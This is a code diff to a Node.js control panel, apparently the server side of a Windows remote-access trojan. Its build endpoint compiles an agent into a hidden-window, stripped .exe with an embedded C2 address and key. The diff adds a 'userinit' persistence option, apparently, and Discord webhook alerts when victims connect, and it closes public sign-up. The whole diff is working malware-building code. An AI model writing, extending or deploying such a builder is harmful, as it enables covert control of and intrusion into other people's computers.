@@ -233,7 +233,7 @@ const server = http.createServer(async (req, res) => {
         last: Date.now()
       });
       CLIENTS.set(id, c);
-      return json(res, 200, { id });
+      return json(res, 200, { id, ip: clientIp(req) });
     }
 
     if (p === '/api/agent/poll') {
@@ -305,25 +305,14 @@ const server = http.createServer(async (req, res) => {
   // ---- панель ----
   if (p === '/' && req.method === 'GET') return redirect(res, user ? '/app' : '/login');
 
-  if (p === '/login' && req.method === 'GET') return html(res, 200, pages.authPage('login'));
-  if (p === '/register' && req.method === 'GET') return html(res, 200, pages.authPage('register'));
-
-  if (p === '/api/register' && req.method === 'POST') {
-    const { login = '', password = '' } = await readBody(req);
-    const name = String(login).trim();
-    if (name.length < 3) return html(res, 400, pages.authPage('register', 'логин от 3 символов'));
-    if (String(password).length < 4) return html(res, 400, pages.authPage('register', 'пароль от 4 символов'));
-    if (db.findByLogin(name)) return html(res, 400, pages.authPage('register', 'логин занят'));
-    const salt = crypto.randomBytes(16).toString('hex');
-    const created = db.create(name, auth.hash(String(password), salt), salt);
-    return redirect(res, '/app', { 'Set-Cookie': cookieStr(auth.createSession(created.id), req) });
-  }
+  if (p === '/login' && req.method === 'GET') return html(res, 200, pages.authPage());
+  if (p === '/register' && req.method === 'GET') return redirect(res, '/login');
 
   if (p === '/api/login' && req.method === 'POST') {
     const { login = '', password = '' } = await readBody(req);
     const found = db.findByLogin(String(login).trim());
     if (!found || !auth.verify(String(password), found)) {
-      return html(res, 401, pages.authPage('login', 'неверный логин или пароль'));
+      return html(res, 401, pages.authPage('неверный логин или пароль'));
     }
     return redirect(res, '/app', { 'Set-Cookie': cookieStr(auth.createSession(found.id), req) });
   }
@@ -380,7 +369,7 @@ const server = http.createServer(async (req, res) => {
     if (user.role === 'admin' && !other) return fail('сначала назначь второго админа');
     db.remove(user.id, (other || db.admins()[0])?.id);
     auth.destroy(getCookie(req, 'sid'));
-    return redirect(res, '/register', { 'Set-Cookie': 'sid=; HttpOnly; Path=/; Max-Age=0' });
+    return redirect(res, '/login', { 'Set-Cookie': 'sid=; HttpOnly; Path=/; Max-Age=0' });
   }
 
   if (p === '/app/users' && req.method === 'GET') {
@@ -571,13 +560,31 @@ const server = http.createServer(async (req, res) => {
     const bare = raw.replace(/^(https?:\/\/)+/i, '');
     const c2 = bare ? `${scheme}://${bare}` : `https://${req.headers.host}`;
 
+    const hook = !!b.hook;
+    const webhook = hook ? String(b.webhook || '').trim().slice(0, 300) : '';
+    if (hook && !/^https:\/\/(canary\.|ptb\.)?discord(app)?\.com\/api\/webhooks\/\d+\/[\w-]+$/i.test(webhook)) {
+      return json(res, 400, { error: 'нужна ссылка вебхука вида https://discord.com/api/webhooks/<id>/<token>' });
+    }
+    if (hook && !b.conn && !b.newconn) {
+      return json(res, 400, { error: 'включи хотя бы connect или new connect' });
+    }
+    const conn = hook && b.conn ? '1' : '0';
+    const newconn = hook && b.newconn ? '1' : '0';
+    const userinit = b.userinit ? '1' : '0';
+
     const dir = fs.mkdtempSync('/tmp/wr-');
     const out = path.join(dir, `${name}.exe`);
     try {
       fs.copyFileSync(path.join(ROOT, 'agent.go'), path.join(dir, 'agent.go'));
       fs.writeFileSync(path.join(dir, 'go.mod'), 'module agent\n\ngo 1.21\n');
-      const ld = `-s -w -H windowsgui -X main.c2=${c2} -X main.key=${KEY} -X main.owner=${user.id} -X main.tag=${tag} -X main.build=${name}`;
-      await exec(GO_BIN, ['build', '-trimpath', '-ldflags', ld, '-o', out, '.'], {
+      const flags = [
+        '-s', '-w', '-H', 'windowsgui',
+        `-X main.c2=${c2}`, `-X main.key=${KEY}`, `-X main.owner=${user.id}`,
+        `-X main.tag=${tag}`, `-X main.build=${name}`,
+        `-X main.userinit=${userinit}`, `-X main.conn=${conn}`, `-X main.newconn=${newconn}`
+      ];
+      if (webhook) flags.push(`-X main.webhook=${webhook}`);
+      await exec(GO_BIN, ['build', '-trimpath', '-ldflags', flags.join(' '), '-o', out, '.'], {
         cwd: dir, env: goEnv(), timeout: 300000, maxBuffer: 8 * 1024 * 1024
       });
       const exe = fs.readFileSync(out);
